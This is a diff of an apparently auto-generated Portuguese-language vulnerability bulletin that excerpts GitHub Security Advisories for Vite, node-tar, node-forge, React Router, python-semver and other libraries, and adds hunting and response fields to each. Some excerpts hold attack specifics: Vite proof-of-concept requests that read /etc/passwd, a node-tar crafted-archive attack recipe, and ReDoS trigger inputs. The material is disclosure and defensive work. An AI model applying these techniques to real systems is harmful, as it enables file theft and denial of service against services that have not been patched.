 `UrlSanitizer` parses URLs with `league/uri`, which follows RFC 3986. For a special scheme written with no authority slashes, such as `http:evil.example`, RFC 3986 yields scheme `http`, host `null` and path `evil.example`. The sanitizer then skips the host allow-list check because the host is null, and with `allowRelativeLinks(true)` it also waives the rejection of hostless URLs, so the URL is kept. Browsers parse the same string per the WHATWG URL standard. There, `//` is optional when the scheme differs from the scheme of the page. The authority is then `evil.example`, and navigation goes to `http://evil.example/`. With the scheme of the page, as `https:evil.example` on an https page, browsers read a relative path instead. So on an https site, the attacker uses `http:`.
 
@@ -1131,29 +459,7 @@ Every form disappears with `allowRelativeLinks(false)`, so the default configura
 
 ### Resolution
 
-The guard now requires the special schemes `http`, `https`, `ftp`, `ws` and `wss` to be followed by exactly `//`, which closes the zero-, one- and three-slash spellings in a single check, and rejects scheme-relative URLs that start with three or more slashes. After parsing, a URL whose au</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 4.3</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-118517 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-c76g-9c4c-gxrw'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140099 — Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus</h3><p><b>Descrição:</b> ### Summary
-
-`pki.privateKeyFromPem()` and `pki.privateKeyFromAsn1()` ignore the RSAPrivateKey version and the otherPrimeInfos field, so a multi-prime RSA key is read with only its first two primes. Signatures made with such a key are invalid, and each one reveals a factor of the modulus to anyone who sees it. Fixed in node-forge 1.4.4.
-
-### Details
-
-RFC 8017 (A.1.2) allows RSA private keys with more than two primes: version 1, with the extra primes in `otherPrimeInfos`. node-forge only supports two-prime keys, but `pki.privateKeyFromAsn1()` in `lib/rsa.js` (used by `pki.privateKeyFromPem()`, PKCS#8 and PKCS#12 key parsing) never checked the version, and ASN.1 validation ignores the extra field. A multi-prime key is therefore read as if it were a two-prime key with modulus n, primes p and q, and the CRT values for p and q.
-
-forge&#x27;s private-key operation uses the CRT with p and q, so its result is correct modulo p*q but not modulo the remaining primes. For a signature s made this way, s^e equals the encoded message modulo p*q but not modulo n, so gcd(s^e - EM, n) = p*q, where EM is the PKCS#1 encoding of the signed message, which a verifier can compute. One signature therefore splits n into p*q and the product of the other primes. For a three-prime key (the usual case; OpenSSL with `rsa_keygen_primes:3`) this reveals the third prime and leaves a two-prime modulus of about two thirds of the size: for a 2048-bit key, a 1366-bit RSA modulus instead of 2048 bits.
-
-Decryption with such a key fails, and the signatures don&#x27;t verify, so applications that use a multi-prime key with forge see errors immediately. Keys generated by forge, by OpenSSL by default, by Node.js and by most other tools are two-prime and not affected.
-
-The fix rejects RSAPrivateKeys with a version other than 0 or with otherPrimeInfos (&quot;Only two-prime RSAPrivateKey version 0 is supported.&quot;). This also rejects two-prime keys with an invalid version, as reported in https://github.com/digitalbazaar/forge/issues/1143.
-
-### Patches
-Fixed in node-forge 1.4.4.
-
-### Workarounds
-Don&#x27;t use multi-prime RSA keys with node-forge. Before loading a key from an untrusted or unknown source, check that its RSAPrivateKey version is 0. Multi-prime keys that were used to sign with node-forge should be replaced, since their signatures reveal a factor of the modulus.
-
-### Related
-- RFC 8017, appendix A.1.2 (RSA private key syntax): https://www.rfc-editor.org/rfc/rfc8017#appendix-A.1.2
-- Issue #1143 (RSAPrivateKey ver</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 3.7</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140099 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-w73w-hhm4-q25p'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141524 — Addressable::Template#match and #extract take variable names from the URI, so a URI can add or reassign variables</h3><p><b>Descrição:</b> ### Impact
+The guard now requires the special schemes `http`, `https`, `ftp`, `ws` and `wss` to be followed by exactly `//`, which closes the zero-, one- and three-slash spellings in a single check, and rejects scheme-relative URLs that start with three or more slashes. After parsing, a URL whose au</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 4.3</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-118517 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-c76g-9c4c-gxrw'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141524 — Addressable::Template#match and #extract take variable names from the URI, so a URI can add or reassign variables</h3><p><b>Descrição:</b> ### Impact
 
 `Addressable::Template#match` and `#extract` take the name of a variable in a `;`, `?` or `&amp;` expression from the URI, not from the template, when the variable isn&#x27;t exploded. The template `/search{?q}` matches `/search?admin=true` and gives `{&quot;q&quot; =&gt; nil, &quot;admin&quot; =&gt; &quot;true&quot;}`: the mapping has a variable the template doesn&#x27;t have, and `q` is missing its value. The URI can also give its value to another of the template&#x27;s variables, which takes the first value it&#x27;s given. `/files{;version}/{id}` matches `/files;id=secret/42` and gives `id` the value `&quot;secret&quot;`, not the `42` in its place in the path.
 
@@ -1547,125 +853,70 @@ The patches for this issue are available [here](https://github.com/symfony/symfo
 
 Symfony would like to thank Vincent Cassiau (CyberVanguard) for reporting the issue and Nicolas Grekas for providing the fix.
 
-Symfony would also like to thank [Bruno Dias](https://github.com/cx-bruno-dias) from Checkmarx for their help getting a CVE assigned.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-123746 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-8f57-m8wj-x65w'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-139997 — React Router: Open redirect via tab character in redirect() paths — bypass of the CVE-2026-53669 / CVE-2026-40181 normalization</h3><p><b>Descrição:</b> Improper redirect URL handling in React Router may allow applications using untrusted redirect destinations to send users to attacker-controlled websites, potentially facilitating phishing attacks.
+Symfony would also like to thank [Bruno Dias](https://github.com/cx-bruno-dias) from Checkmarx for their help getting a CVE assigned.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-123746 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-8f57-m8wj-x65w'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140230 — node-tar PathReservations.getDirs() quadratic memory amplification via unbounded symlink linkpath depth — uncatchable OOM process kill</h3><p><b>Descrição:</b> ### Summary
 
-**Affected Modes:** Data, Framework, RSC Data (unstable), and RSC Framework (unstable).
-
-Exploitation requires an application to use attacker-controlled input as a redirect destination.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-139997 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-7m2v-44vx-v55w'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-139998 — React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling</h3><p><b>Descrição:</b> A vulnerability in React Router’s route matching may cause excessive CPU consumption when processing specially crafted paths, potentially resulting in denial of service.
-
-**Affected Modes:** Declarative, Data, Framework, RSC Data (unstable), and RSC Framework (unstable).
-
-Impact may occur in the browser or on the server, depending on where route matching runs.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-139998 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-x8j4-g9rr-8j87'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-139999 — React Router: Cross-scheme CSRF bypass in Origin validation</h3><p><b>Descrição:</b> A flaw in React Router’s server-side origin validation may allow cross-site request forgery under certain deployment and session configurations, potentially enabling unauthorized actions on behalf of authenticated users.
-
-**Affected Modes:** Framework, RSC Data (unstable), and RSC Framework (unstable).
-
-Exploitation depends on the application’s deployment, authentication cookie configuration, and use of server-side actions.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-139999 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-8wpx-2pj4-ggvx'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140008 — minimatch: Quadratic compile time for long wildcard patterns (regression in 11.0.0 `mergeRows`)</h3><p><b>Descrição:</b> **Summary.** `mergeRows()` (`src/index.ts` ~813-852, introduced in 2e1d896) iterates every part position and, for each row with a wildcard there, copies and joins the whole row to build a Map key. For a pattern made of many wildcard-only path parts this is quadratic in the number of parts, even with a single row. It runs in `new Minimatch`, so any uncached pattern pays it.
-
-**Measured** on 11.0.6 with a pattern of `*` parts joined by `/`: 1000 parts 22 ms, 2000 parts 72 ms, 4000 parts 190 ms, 8000 parts 805 ms (about 4× per doubling). Extrapolated to the 64 KB pattern limit (~32,000 parts), one compile blocks for roughly 13 s. A leading brace group of distinct words multiplies the rows and the cost.
-
-**Suggested fix.** Build merge keys incrementally (or hash per position) instead of joining the full row at each position, or skip merging when there is only one row; and count the work against `braceExpandMax` or a new limit.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140008 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-cf2h-pxjq-68xw'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140010 — HTML Minifier Next: Regular expressions in `minify()` cause O(n²) backtracking on ignored and custom-fragment content</h3><p><b>Descrição:</b> ## Summary
-
-html-minifier-next finds the last HTML tag inside htmlmin:ignore blocks with the expression /[\s\S]*&lt;(\/?[a-zA-Z][\w:-]*)/. A large ignore block without a matching tag makes the greedy prefix rescan the content, so the public minify() API takes about 89 seconds for 256 KB.
-
-A second expression with the same flaw, `/^(\s*)[\s\S]?(\s)$/`, splits whitespace off matches of `ignoreCustomFragments`. A long whitespace run inside such a fragment triggers it with default options, since the default fragments cover `&lt;? … ?&gt;` and `&lt;% … %&gt;` (64 KB: about 3.3 s).
-
-## Affected component and version
-
-- Repository: `j9t/html-minifier-next`
-- Affected version(s): Affected version(s): all releases up to and including 9.1.1
-- Component: src/htmlminifier.js:691 (`RE_LAST_HTML_TAG`), :1795 (exec on `htmlmin:ignore` content, requires `collapseWhitespace`); src/htmlminifier.js:1279 (whitespace split of `ignoreCustomFragments` matches, default options)
-- Status: the vulnerable expression is present at the referenced revision; no fix was identified at the time of reporting.
-
-html-minifier is affected as well: The custom-fragment issue dates back to html-minifier 3.1.1, and 5.0.0, rebuilt on HTML Minifier Next 9.1.1, carries both.
-
-## Reproduction input
-
-minify() on a document containing a large htmlmin:ignore block whose content is plain text with no &#x27;&lt;tag&#x27; terminator (N=256000 characters).
-
-## Measured timings
-
-The following values were measured against the real code path described above. Times are wall-clock milliseconds.
-
-```
-node e2e_htmlmin2.mjs → &quot;n=4000 len=4021 ms=5.8 / n=8000 len=8021 ms=20.8 / n=16000 len=16021 ms=92.7 / n=32000 len=32021 ms=333.0&quot;；node -e（64000/128000/256000）→ 1461 / 16511 / 89226 ms。源码 src/htmlminifier.js:691 `const RE_LAST_HTML_TAG = /[\s\S]*&lt;(\/?[a-zA-Z][\w:-]*)/;`，使用点 :1795 `RE_LAST_HTML_TAG.exec(content)`；公开入口 :2997 `export const minify = async function (value, options)`。control（短 ignore 块）ms&lt;1。
-```
-
-Additional finding (maintainer)
-
-Input: `&lt;p&gt;&lt;?php a&#x27; + &#x27; &#x27;.repeat(n) + &#x27;a ?&gt;&lt;/p&gt;`, minify() with default options.
-
-n=8000: 67 ms · n=16000: 206 ms · n=32000: 840 ms · n=64000: 3332 ms
-
-The lazy `[\s\S]?` retries `(\s)$` across the whole whitespace run at each step.
-
-## Impact
-
-A modest attacker-controlled input drives superlinear or unbounded regular-expression backtracking (or recursive stack exhaustion), occupying a CPU core for seconds to minutes and enabling denial of service against the affected service or library consumer.
-
-## Suggeste</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140010 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-9wmg-23wv-h297'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140095 — python-semver: Super-quadratic ReDoS in _LAST_NUMBER via attacker-controlled version strings</h3><p><b>Descrição:</b> ## Summary
-`python-semver/python-semver` is the Python Semantic Versioning library published on PyPI as `semver`. At `src/semver/version.py:95` it defines:
-
-```python
-_LAST_NUMBER = re.compile(r&quot;(?:[^\d]*(\d+)[^\d]*)+&quot;)
-```
-
-The pattern is used by `bump_build()` to find and increment the last numeric component of a version string&#x27;s build metadata. Its outer repeated group `(?:[^\d]*(\d+)[^\d]*)+` contains two unbounded `[^\d]*` quantifiers plus `\d+`, and adjacent repetitions can consume the same run of non-digit characters. When the build metadata is a long alphabetic string with no digits, the engine must try an enormous number of ways to divide that run among the quantifiers before the overall match fails, producing super-quadratic catastrophic backtracking, a CWE-1333 (Inefficient Regular Expression Complexity / ReDoS) condition.
-
-The vulnerability is reachable end to end through the public API `semver.Version.parse(&quot;1.0.0+&quot; + &quot;a&quot; * N).bump_build()`: the library&#x27;s `BUILD_IDENTIFIER` rule is `[0-9a-zA-Z-]+`, so an arbitrarily long all-letter build identifier parses successfully and is then passed to the vulnerable search. The untrusted input surface is any version string supplied by an external party: package manifests and dependency constraints, version validation in CI and release pipelines, registry metadata, SBOM imports, update-check services, and multi-tenant version-policy validation. A roughly 32 KB build identifier blocks the parsing process for about 15 seconds, and longer values reach minute scale. Python&#x27;s regular-expression engine cannot be interrupted by a timeout during that work.
-
-The ambiguity inside `_LAST_NUMBER` is structural: the trailing `[^\d]*` of one iteration and the leading `[^\d]*` of the next iteration can consume the same characters, and there is no separator that forces a unique division. With no digit anywhere in the input, the engine keeps generating new candidate partitions for the outer `+`, each of which must then fail at the mandatory digits, until the search has explored a combinatorial number of possibilities. The control run with interleaved digits confirms that the presence of a matchable `\d` collapses the search to linear time.
-
-## Affected version
-- Repository: `python-semver/python-semver`; package: `semver`.
-- Affected release: latest release tag `3.1.0`, with master HEAD `f3c7138120d7f49e190bd7c555c6e7eb155b482d`; the pattern is present in both and unfixed.
-- Regex definition: `src/semver/version.py:95`.
-- </p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140095 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-3qgw-g8j9-rcg4'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140098 — Vite [beta only]: files otuside `server.fs.allow` and not included in `server.fs.deny` can be served by two requests using `?worker`</h3><p><b>Descrição:</b> &gt; [!IMPORTANT]
-&gt; **This advisory only affects beta versions.**
-
-### Summary
-
-With 8.4.0-beta.1, the contents of files that are outside [`server.fs.allow`](https://vite.dev/config/server-options#server-fs-allow) and not included in [`server.fs.deny`](https://vite.dev/config/server-options#server-fs-deny) can be returned to the browser.
-
-### Impact
-
-Only apps that match the following conditions are affected:
-
-- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))
-- the sensitive file exists is not specified by [server.fs.deny](https://vite.dev/config/server-options#server-fs-deny)
-- Uses v8.4.0-beta.1
+node-tar&#x27;s PathReservations.getDirs() materializes every parent-directory prefix of a given path as individual strings — an O(N²) operation. The existing maxDepth guard applies only to entry.path, not to entry.linkpath. A crafted archive with a shallow entry.path and a deeply-nested linkpath bypasses the guard entirely, forcing a catastrophic heap allocation. The resulting V8 OOM is uncatchable — try/catch, Promise .catch(), and process.on(&#x27;uncaughtException&#x27;) all fail to intercept it. A 181-byte gzip archive is sufficient to instantly kill any Node.js process attempting extraction.
 
 ### Details
 
-In 8.4.0-beta.1, a dev server can be made to serve any file outside `server.fs.allow` that is not matched by `server.fs.deny`, with two unauthenticated GET requests and no preconditions:
+ROOT CAUSE
 
-1. `GET /@fs/&lt;absolute-path&gt;?worker&amp;import`. The worker plugin generates a `WorkerWrapper` module whose body embeds the request-chosen path, and in doing so registers the absolute path in `config.environments.client.safeModulePaths`.
-2. `GET /@fs/&lt;absolute-path&gt;` 200 with the file content. The safeModulePaths check short-circuits before the `fs.allow` check.
+node-tar enforces a maxDepth=1024 segment cap on entry.path via its CHECKPATH routine. This guard is entirely absent for entry.linkpath — the target path of a symlink entry. PathReservations.reserve() unconditionally pushes entry.linkpath into its path list without any depth validation.
 
-Only `server.fs.deny` matches keep working after registration. `?sharedworker&amp;import` triggers the same flow, and `?wasm` / `?init&amp;import` / `?source&amp;import` queries register `.wasm` files the same way.
+getDirs() then materializes every parent-directory prefix of that path as individual JavaScript strings. For a linkpath with N segments this produces N strings of average length N/2, totaling O(N²) memory. A linkpath with 10000 segments causes instant catastrophic heap exhaustion.
 
-This is new in 8.4. The poisoning write (`fileToDevUrl` → `safeModulePaths.addId`) was introduced by commit https://github.com/vitejs/vite/commit/e258ce140eef64cf89ff38c410125abd8726f274 (https://github.com/vitejs/vite/pull/23168).
+The GNU K (LongLink) extended-header mechanism allows a linkpath up to 1 MiB, roughly 524000 segments, which theoretically yields a ~275 GB memory allocation target.
 
-### PoC
+AFFECTED CODE
 
-Minimal reproduction (two requests):
+src/path-reservations.ts — getDirs() function
+src/path-reservations.ts — reserve() function (no depth check before pushing linkpath)
+The CHECKPATH routine in extract handling — only validates entry.path, not entry.linkpath
 
-```
-# 1) Before registration — correctly denied
-GET /@fs/etc/passwd
--&gt; 403 Restricted (&quot;The request id /etc/passwd is outside...&quot;)
+ATTACK VECTOR
 
-# 2) Register the path via the worker query
-GET /@fs/etc/passwd?worker&amp;import
--&gt; 200
--&gt; body: export default function WorkerWrapper(options) {
-     return new Worker(&quot;/@fs/etc/passwd?worker_file&amp;type=module&quot;, ...)
-   }
+1. Craft a tar archive with a GNU K LongLink record that sets linkpath to N segments deep (a/a/a/.../x)
+2. Keep entry.path shallow (e.g. &quot;ln&quot;) so the maxDepth guard passes
+3. Compress with gzip — 10000-segment archive compresses to 181 bytes
+4. Send to any service accepting .tar or .tar.gz uploads
 
-# 3) Read — now allowed
-GET /@fs/etc/passwd
--&gt; 200 (text/javascript)
--&gt; body: root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:...
-```</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140098 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-qppr-rxr4-jjq2'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140234 — node-tar: Incomplete NUL-byte truncation in ustar, GNU, and PAX names causes name differentials and async crashes</h3><p><b>Descrição:</b> ### Summary
+THE UNCATCHABLE FAILURE MODE
+
+The OOM occurs during PathReservations processing, before any filesystem syscall. V8 heap exhaustion at this stage cannot be intercepted by any JavaScript error handler. The process aborts with FATAL ERROR: Reached heap limit Allocation failed — JavaScript heap out of memory. No graceful recovery is possible.
+
+VERIFIED RESULTS (Termux, Node.js v24.18.0, tar 7.5.22)
+
+N=2000: 114MB heap, extracts normally
+N=5000 (12KB archive): 673MB heap, 3.9 seconds, ~55000x memory amplification
+N=10000 (22KB archive): instant fatal OOM, process aborted
+181-b</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140230 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-xm6h-2993-3ch9'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140231 — node-tar: Decompression within the ratio limit is buffered in memory without backpressure, and zero-size entries queue without bound</h3><p><b>Descrição:</b> ### Summary
+
+The GHSA-23hp-3jrh-7fp fix (7.5.19, commit 2812e93) aborts when the total decompressed size exceeds `maxDecompressionRatio` times the compressed size. That limits total work, not how much is held in memory at once. When reading from a file, each read chunk is inflated synchronously and its output is buffered in a paused `ReadEntry`, so memory use isn&#x27;t bounded while staying under the ratio. In the same write, zero-size entries are queued without any limit.
+
+### Details
+
+| # | Location | Default options |
+|---|---|---|
+| VULN-008 | `src/parse.ts:576-577, 551-555, 343` → `src/read-entry.ts:131` | Yes (`x({file})`, `t({file})`) |
+| VULN-011 | `src/parse.ts:268-273` (same root cause) | Yes |
+
+### Proof of concept
+
+`exploit_tests/test_vuln_008_*` and `_011_` measure memory for a control archive and an attack archive against the unmodified 7.5.22 build. Output is in `exploit_tests/evidence/`. The tests were run on macOS.
+
+### Impact
+
+A service that extracts or lists untrusted compressed archives can be made to use much more memory than the archive size suggests, without hitting the ratio limit.
+
+### Suggested fix
+
+Queue compressed input and inflate in small slices only while consumers aren&#x27;t paused, and stop accepting zero-size entries while the queue is non-empty. One patch covering both was validated on a copy of the source (`fixes/VULN-008.diff`).
+
+**Versions:** tested on 7.5.22 (main @ 2a22bfc). 7.5.23 changes only the publishing workflow (no `src/` changes), so it is affected too.
+
+### Reproduction bundle
+
+A bundle with the tests, recorded evidence and proposed fix diffs for this report is ready. This form takes no attachments, so I&#x27;ll add it to the temporary private fork, or send it however you prefer.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140231 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-9hmx-4f52-v64x'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140234 — node-tar: Incomplete NUL-byte truncation in ustar, GNU, and PAX names causes name differentials and async crashes</h3><p><b>Descrição:</b> ### Summary
 
 Names are cut at the first NUL with `.replace(/\0.*/, &#x27;&#x27;)`. Without the `s` flag, `.` doesn&#x27;t match `\n`, `\r`, U+2028 or U+2029. If one of these follows the NUL, only part of the name is removed, and the NUL remains. The GHSA-gvwx-54wh-qm9j fix (7.5.17, commit 7a635c2) added this regex for PAX values on the assumption that PAX lines can&#x27;t contain line terminators. The same regex is also used for ustar names and for GNU long-name/long-link data.
 
@@ -2103,45 +1354,4 @@ When one of the two reserved strings is an ancestor directory of the other, the 
 The collision can be introduced by three independent, attacker-controlled routes, all validated:
 1. A literal `Link` / `SymbolicLink` header whose `linkpath` is a hierarchical relative of its `path`.
 2. A PAX extended-header `linkpath` record attached to a plain `File` entry (the &quot;linkpath forbidden&quot; check runs on the raw header before PAX fields are applied, so a File can carry a linkpath). See advisory 03.
-3. A GNU long-linkname (`K` / `NextFileHasLongLinkpath`) entry assigning a hierarchical link</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140251 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-98v3-7xjr-fg83'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140252 — node-tar UnpackSync never completes sync-stream extraction after any failing entry (PEND/UNPEND imbalance)</h3><p><b>Descrição:</b> ### Summary
-When node-tar&#x27;s synchronous stream extraction (`tar.x({ sync: true })` without the `file` option, or a directly-constructed `UnpackSync` stream) processes any archive entry that fails, the stream never emits `end`, `finish`, or `close`. A single failing entry, for example a hardlink whose target does not exist (one 512-byte entry), emits a `TAR_ENTRY_ERROR` warning and then hangs the stream. Consumers that await stream completion hang indefinitely on hostile or merely damaged input, with no error to catch because the warning is non-fatal by design.
-
-### Details
-`Unpack` (async) brackets each entry&#x27;s filesystem work with `[PEND]()` / `[UNPEND]()` to hold the stream open until every entry settles; `[MAYBECLOSE]` emits completion only when `PENDING === 0`:
-
-```ts
-// src/unpack.ts:244-246
-[MAYBECLOSE]() { if (this[ENDED] &amp;&amp; this[PENDING] === 0) { /* emit prefinish/finish/end */ } }
-// src/unpack.ts:436-447  (inherited by UnpackSync)
-[ONERROR](er, entry) {
-  if (er.name === &#x27;CwdError&#x27;) this.emit(&#x27;error&#x27;, er)
-  else { this.warn(&#x27;TAR_ENTRY_ERROR&#x27;, er, { entry }); this[UNPEND](); entry.resume() }   // PENDING--
-}
-// src/unpack.ts:728-729  async CHECKFS pends...
-[CHECKFS](entry) { this[PEND](); ... }
-```
-
